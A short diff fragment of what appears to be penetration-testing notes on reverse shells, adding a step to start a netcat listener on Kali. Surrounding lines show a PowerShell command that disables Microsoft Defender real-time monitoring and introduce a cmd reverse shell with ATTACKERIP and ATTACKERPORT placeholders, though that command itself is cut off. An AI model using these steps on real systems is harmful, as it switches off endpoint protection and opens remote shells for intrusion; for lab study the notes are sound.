@@ -10,6 +10,7 @@
 * Look at the nc listener on the host kali machine and a reverse bash shell should be connected with the target
 
 ### Windows Reverse Shell
+* Setup netcat listener on Kali: `nc -nlvp 4449`
 * Turn off Microsoft Defender using admin PowerShell: `Set-MpPreference -DisableRealTimeMonitoring $true`
 
 * Below is a reverse shell command used in cmd (Make sure to change `ATTACKERIP` and `ATTACKERPORT`):
